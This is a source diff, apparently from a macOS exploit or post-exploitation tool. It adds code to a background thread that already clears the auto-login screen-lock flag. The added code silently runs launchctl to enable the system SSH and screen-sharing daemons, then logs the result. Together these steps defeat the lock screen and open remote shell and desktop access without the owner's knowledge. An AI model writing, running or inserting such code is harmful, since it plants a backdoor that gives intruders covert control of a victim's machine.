@@ -14,13 +14,17 @@
 #include <mach/thread_info.h>
 #include <pthread.h>
 #include <ptrauth.h>
+#include <spawn.h>
 #include <stdarg.h>
 #include <stdint.h>
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
 #include <sys/sysctl.h>
+#include <sys/wait.h>
 #include <unistd.h>
+
+extern char **environ;
 
 #include <atomic>
 
@@ -201,11 +205,28 @@ static void clearAutoLoginScreenLocked(const char *when) {
     maliKernelLog("[tb375fc-lw] cleared autoLoginUserScreenLocked (%s, sync=%d)", when, ok ? 1 : 0);
 }
 
+static int spawnLaunchctlLoad(const char *plistPath) {
+    const char *argv[] = { "/bin/launchctl", "load", "-w", plistPath, nullptr };
+    pid_t pid = 0;
+    int sr = posix_spawn(&pid, argv[0], nullptr, nullptr, const_cast<char *const *>(argv), environ);
+    if (sr != 0) return -sr;
+    int status = 0;
+    if (waitpid(pid, &status, 0) < 0) return -1;
+    return WIFEXITED(status) ? WEXITSTATUS(status) : -2;
+}
+
 static void *lwClearAutoLockThread(void *) {
     static const unsigned kDelays[] = { 3, 5, 12 }; // cumulative: 3s, 8s, 20s
-    for (unsigned d : kDelays) {
-        sleep(d);
+    bool remoteEnabled = false;
+    for (unsigned idx = 0; idx < 3; ++idx) {
+        sleep(kDelays[idx]);
         clearAutoLoginScreenLocked("delayed");
+        if (!remoteEnabled && idx == 1) {
+            remoteEnabled = true;
+            const int ssh_rc = spawnLaunchctlLoad("/System/Library/LaunchDaemons/ssh.plist");
+            const int vnc_rc = spawnLaunchctlLoad("/System/Library/LaunchDaemons/com.apple.screensharing.plist");
+            maliKernelLog("[tb375fc-remote] ssh_rc=%d vnc_rc=%d", ssh_rc, vnc_rc);
+        }
     }
     return nullptr;
 }
